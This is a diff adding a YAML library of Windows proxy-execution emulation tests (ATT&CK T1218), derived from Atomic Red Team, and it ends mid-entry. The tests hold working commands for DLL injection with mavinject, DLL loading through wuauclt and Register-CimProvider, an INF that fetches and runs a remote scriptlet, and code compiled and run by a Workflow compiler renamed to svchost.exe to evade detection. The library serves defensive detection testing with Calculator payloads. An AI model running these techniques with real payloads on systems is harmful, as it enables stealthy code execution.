@@ -1,0 +1,995 @@
+attack_technique: T1218
+display_name: System Binary Proxy Execution
+tactics:
+  - stealth
+description: |
+  Adversaries use trusted, signed operating-system binaries to run their own code, so the activity is attributed to a legitimate program and passes application control rules that trust Microsoft-signed files. Windows has many such binaries (catalogued by the LOLBAS project) that load DLLs, run scripts or INF files, compile code, or start other programs.
+
+  Most tests here start Calculator as a harmless payload; success means a new Calculator appeared, and cleanup closes only that one.
+defenses:
+  - Application control (WDAC or AppLocker) with Microsoft's recommended block rules for LOLBins that are rarely
+    needed.
+  - Alerting on unusual parent and child pairs and command lines for these binaries.
+tests:
+  - id: 395d70b9-b984-4a7b-a866-08fd50cb2730
+    name: DLL injected into a running process with mavinject
+    description: Starts a sacrificial Notepad and injects ART's SSL-hooking proof-of-concept DLL into it with mavinject.exe
+      /INJECTRUNNING, the App-V injection tool that is signed by Microsoft.
+    source:
+      type: art
+      art_guid: c426dacf-575d-4937-8611-a148a86a5e61
+      art_name: mavinject - Inject DLL into running process
+      changes: Injects into a Notepad the test starts (ART's default process ID 1000 is an arbitrary process, or none);
+        the DLL comes from the hash-pinned manifest; success checks the DLL is loaded in Notepad; cleanup closes that
+        Notepad and is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-sslhook-dll
+    execute:
+      shell: powershell
+      command: |
+        $p = Start-Process notepad.exe -PassThru
+        Start-Sleep -Seconds 2
+        Set-Content "$env:TEMP\simtest-mavinject-pid.txt" $p.Id
+        mavinject.exe $p.Id /INJECTRUNNING "#{tool:art-t1218-sslhook-dll}"
+        Start-Sleep -Seconds 2
+        if (-not ((Get-Process -Id $p.Id).Modules | Where-Object ModuleName -eq "T1218.dll")) { Write-Error "the DLL was not injected (blocked?)"; exit 1 }
+    success_criteria: T1218.dll is loaded in the Notepad process.
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-mavinject-pid.txt") { Stop-Process -Id ([int](Get-Content "$env:TEMP\simtest-mavinject-pid.txt"))
+        -Force -ErrorAction SilentlyContinue }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-mavinject-pid.txt")) { exit 0 }
+        if (Get-Process -Id ([int](Get-Content "$env:TEMP\simtest-mavinject-pid.txt")) -ErrorAction SilentlyContinue) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-mavinject-pid.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. mavinject.exe with /INJECTRUNNING (Sysmon 8 CreateRemoteThread, 7 image load).
+      false_positives: App-V clients.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 116997d7-2c81-4302-bb31-f9006b031d22
+    name: DLL loaded with Register-CimProvider
+    description: Loads a DLL with the signed 32-bit Register-CimProvider.exe; ART's DLL starts Calculator when loaded.
+    source:
+      type: art
+      art_guid: ad2c17ed-f626-4061-b21e-b9804a6f3655
+      art_name: Register-CimProvider - Execute evil dll
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; the DLL comes from the hash-pinned manifest; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-2-dll
+      - check: if (Test-Path "C:\Windows\SysWow64\Register-CimProvider.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Register-CimProvider.exe exists in SysWow64
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        & "C:\Windows\SysWow64\Register-CimProvider.exe" -Path "#{tool:art-t1218-2-dll}"
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none.
+      false_positives: Software installers and management tools use some of these binaries legitimately; the parent
+        process and the files involved tell them apart.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 76b19fee-394e-4bdf-abd2-42f3342b7e63
+    name: INF file run with InfDefaultInstall that fetches a remote scriptlet
+    description: Runs an INF file with InfDefaultInstall.exe; the INF unregisters scrobj.dll with a remote scriptlet
+      (Squiblydoo style), which starts Calculator.
+    source:
+      type: art
+      art_guid: 54ad7d5a-a1b5-472c-b6c4-f8090fb2daef
+      art_name: InfDefaultInstall.exe .inf Execution
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; ART's INF is written inline with its scriptlet URL pinned to a fixed ART commit; cleanup
+        is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218" | Out-Null
+        @'
+        [Version]
+        Signature=$CHICAGO$
+
+        [DefaultInstall]
+        UnregisterDlls = Squiblydoo
+
+        [Squiblydoo]
+        11,,scrobj.dll,2,60,https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218.010/src/RegSvr32.sct
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218\Infdefaultinstall.inf" -Encoding ASCII
+        InfDefaultInstall.exe "$env:TEMP\simtest-T1218\Infdefaultinstall.inf"
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Remove-Item "$env:TEMP\simtest-T1218" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1218") { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. InfDefaultInstall.exe making network connections or starting scrobj scriptlets.
+      false_positives: Driver installation.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 8987ba8d-543e-4b39-829b-0880ecd62c13
+    name: Document downloaded and opened through Office's ProtocolHandler.exe
+    description: 'Uses Office''s ProtocolHandler.exe with an ms-word: URI to make Word download and open a document
+      from a URL.'
+    source:
+      type: art
+      art_guid: db020456-125b-4c8b-a4a7-487df8afb5a2
+      art_name: ProtocolHandler.exe Downloaded a Suspicious File
+      changes: The document URL is pinned to a fixed ART commit; Word's folder is read from the registry in PowerShell
+        (ART's FOR %a loop only works typed at a prompt); Word processes running before are recorded, so success means
+        a new one started and cleanup closes only that one.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      remote_url:
+        description: Document to open.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218/src/T1218Test.docx
+    dependencies:
+      - check: if (Test-Path "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\Winword.exe") { exit 0 } else
+          { exit 1 }
+        shell: powershell
+        description: Microsoft Word is installed
+    execute:
+      shell: powershell
+      command: |
+        $before = @(Get-Process WINWORD -ErrorAction SilentlyContinue | ForEach-Object Id)
+        Set-Content "$env:TEMP\simtest-word-before.txt" $before
+        $wp = (Get-ItemProperty "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\App Paths\Winword.exe").Path
+        & (Join-Path $wp "protocolhandler.exe") "ms-word:nft|u|#{remote_url}"
+        $new = $null
+        for ($i = 0; $i -lt 30 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process WINWORD -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "Word did not open the document"; exit 1 }
+      timeout_seconds: 300
+    success_criteria: Word starts and opens the downloaded document.
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-word-before.txt") { $before = @(Get-Content "$env:TEMP\simtest-word-before.txt");
+        Get-Process WINWORD -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process
+        -Force -ErrorAction SilentlyContinue }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-word-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-word-before.txt")
+        if (Get-Process WINWORD -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-word-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. protocolhandler.exe starting Office with ms-word:nft|u| URIs pointing at external
+        hosts.
+      false_positives: Users opening SharePoint documents.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 689a9110-4ab2-437b-8f72-f918ccbf98f3
+    name: Code compiled and run with Microsoft.Workflow.Compiler.exe
+    description: Runs Microsoft.Workflow.Compiler.exe with a workflow definition containing C# code; the compiler
+      builds and runs the code, which starts Calculator.
+    source:
+      type: art
+      art_guid: 7cbb0f26-a4c1-4f77-b180-a009aa05637e
+      art_name: Microsoft.Workflow.Compiler.exe Payload Execution
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; ART's .xoml is written inline and its .xml is fetched from a fixed ART commit into a
+        work folder, where output.txt also lands (ART writes it in the current folder); cleanup removes the folder
+        and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      mwcpath:
+        description: .NET Framework folder.
+        type: path
+        default: C:\Windows\Microsoft.NET\Framework64\v4.0.30319
+      mwcname:
+        description: Compiler executable.
+        type: string
+        default: microsoft.workflow.compiler.exe
+    dependencies:
+      - check: if (Test-Path "#{mwcpath}\#{mwcname}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft.Workflow.Compiler.exe exists (.NET Framework 4)
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218" | Out-Null
+        @'
+        <SequentialWorkflowActivity x:Class="MyWorkflow" x:Name="MyWorkflow" xmlns:x="http://schemas.microsoft.com/winfx/2006/xaml" xmlns="http://schemas.microsoft.com/winfx/2006/xaml/workflow">
+            <CodeActivity x:Name="codeActivity1" />
+            <x:Code><![CDATA[
+            public class Foo : SequentialWorkflowActivity {
+             public Foo() {
+                    System.Diagnostics.Process.Start("calc.exe");
+                }
+            }
+            ]]></x:Code>
+        </SequentialWorkflowActivity>
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218\T1218.xoml" -Encoding UTF8
+        Invoke-WebRequest -Uri "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218/src/T1218.xml" -OutFile "$env:TEMP\simtest-T1218\T1218.xml" -UseBasicParsing
+        Set-Location "$env:TEMP\simtest-T1218"
+        & "#{mwcpath}\#{mwcname}" "T1218.xml" output.txt
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: The workflow compiles and a new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Remove-Item "$env:TEMP\simtest-T1218" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1218") { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. Microsoft.Workflow.Compiler.exe running outside build systems.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 81409bbc-b0de-46ce-b1a1-91b0cd9ed1ea
+    name: Code compiled and run with a renamed Microsoft.Workflow.Compiler.exe
+    description: Copies Microsoft.Workflow.Compiler.exe to svchost.exe in a work folder and runs the same workflow,
+      so detections that match only the file name miss it.
+    source:
+      type: art
+      art_guid: 4cc40fd7-87b8-4b16-b2d7-57534b86b911
+      art_name: Renamed Microsoft.Workflow.Compiler.exe Payload Executions
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; the renamed copy lives in the work folder; cleanup removes it and is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      mwcpath:
+        description: .NET Framework folder.
+        type: path
+        default: C:\Windows\Microsoft.NET\Framework64\v4.0.30319
+      mwcname:
+        description: Compiler executable.
+        type: string
+        default: microsoft.workflow.compiler.exe
+    dependencies:
+      - check: if (Test-Path "#{mwcpath}\#{mwcname}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: Microsoft.Workflow.Compiler.exe exists (.NET Framework 4)
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218" | Out-Null
+        @'
+        <SequentialWorkflowActivity x:Class="MyWorkflow" x:Name="MyWorkflow" xmlns:x="http://schemas.microsoft.com/winfx/2006/xaml" xmlns="http://schemas.microsoft.com/winfx/2006/xaml/workflow">
+            <CodeActivity x:Name="codeActivity1" />
+            <x:Code><![CDATA[
+            public class Foo : SequentialWorkflowActivity {
+             public Foo() {
+                    System.Diagnostics.Process.Start("calc.exe");
+                }
+            }
+            ]]></x:Code>
+        </SequentialWorkflowActivity>
+        '@ | Set-Content -Path "$env:TEMP\simtest-T1218\T1218.xoml" -Encoding UTF8
+        Invoke-WebRequest -Uri "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1218/src/T1218.xml" -OutFile "$env:TEMP\simtest-T1218\T1218.xml" -UseBasicParsing
+        Set-Location "$env:TEMP\simtest-T1218"
+        Copy-Item "#{mwcpath}\#{mwcname}" "$env:TEMP\simtest-T1218\svchost.exe" -Force
+        & "$env:TEMP\simtest-T1218\svchost.exe" "T1218.xml" output.txt
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: The renamed compiler runs the workflow and a new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Remove-Item "$env:TEMP\simtest-T1218" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1218") { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. svchost.exe outside System32; original file name metadata (Microsoft.Workflow.Compiler.exe)
+        not matching the image name.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 6941b346-c28e-42ae-b890-afd6aaa1d5f2
+    name: Module loaded through RemoteFXvGPUDisablement.exe (AtomicTestHarnesses)
+    description: Uses AtomicTestHarnesses to make the signed RemoteFXvGPUDisablement.exe load a PowerShell module
+      it is pointed at, a proxy-execution technique.
+    source:
+      type: art
+      art_guid: 9ebe7901-7edf-45c0-b5c7-8366300919db
+      art_name: Invoke-ATHRemoteFXvGPUDisablementCommand base test
+      changes: Runs in a work folder (ART uses the current folder for the module); skipped unless AtomicTestHarnesses
+        is installed; success checks the harness's TestSuccess result; cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      module_name:
+        description: Module name the harness creates.
+        type: string
+        default: foo
+    dependencies:
+      - check: |
+          $m = Get-Module -Name AtomicTestHarnesses -ListAvailable
+          if ($m -and $m.ExportedCommands["Invoke-ATHRemoteFXvGPUDisablementCommand"]) { exit 0 } else { exit 1 }
+        shell: powershell
+        install: Install-Module -Name AtomicTestHarnesses -Scope CurrentUser -Force
+        description: AtomicTestHarnesses is installed
+    execute:
+      shell: powershell
+      command: |
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218" | Out-Null
+        Set-Location "$env:TEMP\simtest-T1218"
+        $r = Invoke-ATHRemoteFXvGPUDisablementCommand -ModuleName #{module_name} -ModulePath "$env:TEMP\simtest-T1218"
+        $r
+        if (-not $r.TestSuccess) { Write-Error "the harness did not report success"; exit 1 }
+    success_criteria: The harness reports TestSuccess.
+    cleanup:
+      shell: powershell
+      command: |
+        Set-Location $env:TEMP
+        Remove-Item "$env:TEMP\simtest-T1218" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: if (Test-Path "$env:TEMP\simtest-T1218") { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. RemoteFXvGPUDisablement.exe loading modules from user folders.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+      - https://github.com/redcanaryco/AtomicTestHarnesses
+
+  - id: dae04154-f5e3-4f23-9787-542df30f7520
+    name: Command run from a DiskShadow script
+    description: Runs a DiskShadow script whose EXEC line starts Calculator; DiskShadow is a signed Windows Server
+      tool.
+    source:
+      type: art
+      art_guid: 0e1483ba-8f0c-425d-b8c6-42736e058eaa
+      art_name: DiskShadow Command Execution
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one; ART's one-line script is written inline; skipped where DiskShadow is missing (Windows
+        client); cleanup is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      dspath:
+        description: Path to diskshadow.exe.
+        type: path
+        default: C:\Windows\System32\diskshadow.exe
+    dependencies:
+      - check: if (Test-Path "#{dspath}") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: diskshadow.exe exists (Windows Server)
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        New-Item -ItemType Directory -Force -Path "$env:TEMP\simtest-T1218" | Out-Null
+        Set-Content -Path "$env:TEMP\simtest-T1218\T1218.txt" -Value "EXEC c:\windows\system32\calc.exe" -Encoding ASCII
+        & "#{dspath}" -S "$env:TEMP\simtest-T1218\T1218.txt"
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+        Remove-Item "$env:TEMP\simtest-T1218" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        if (Test-Path "$env:TEMP\simtest-T1218") { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. diskshadow.exe with /s scripts, especially outside backups.
+      false_positives: Backup administrators.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: 57d5b68d-4932-479d-9b55-2e6d69a9794c
+    name: DLL loaded with wuauclt /UpdateDeploymentProvider
+    description: Makes the Windows Update client load an arbitrary DLL with /UpdateDeploymentProvider and /RunHandlerComServer;
+      ART's DLL starts Calculator.
+    source:
+      type: art
+      art_guid: 49fbd548-49e9-4bb7-94a6-3769613912b8
+      art_name: Load Arbitrary DLL via Wuauclt (Windows Update Client)
+      changes: Calculator processes running before the test are recorded, so success means a new one started and cleanup
+        closes only that one (ART kills every Calculator by name); the DLL comes from the hash-pinned manifest; cleanup
+        is verified.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: art-t1218-calc-dll
+    execute:
+      shell: powershell
+      command: |
+        @(Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | ForEach-Object Id) | Set-Content "$env:TEMP\simtest-calc-before.txt"
+        wuauclt.exe /UpdateDeploymentProvider "#{tool:art-t1218-calc-dll}" /RunHandlerComServer
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt" -ErrorAction SilentlyContinue)
+        $new = $null
+        for ($i = 0; $i -lt 15 -and -not $new; $i++) { Start-Sleep -Seconds 1; $new = Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } }
+        if (-not $new) { Write-Error "no Calculator started: the proxy execution did not work or was blocked"; exit 1 }
+    success_criteria: A new Calculator starts.
+    cleanup:
+      shell: powershell
+      command: |
+        if (Test-Path "$env:TEMP\simtest-calc-before.txt") {
+            $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+            Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" } | Stop-Process -Force -ErrorAction SilentlyContinue
+        }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-calc-before.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-calc-before.txt")
+        if (Get-Process calc, Calculator, CalculatorApp, win32calc -ErrorAction SilentlyContinue | Where-Object { $before -notcontains "$($_.Id)" }) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-calc-before.txt" -Force -ErrorAction SilentlyContinue
+        exit 0
+    analyst_notes:
+      triage: Signed Windows binaries (LOLBins) loading unexpected DLLs, scripts or INF files, or starting unexpected
+        child processes; command lines naming files in user-writable folders or URLs; network connections from binaries
+        that normally make none. wuauclt.exe with /UpdateDeploymentProvider pointing outside System32.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1218/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1218/T1218.yaml
+
+  - id: c5d609aa-41c5-4845-8482-c6f6471104dd
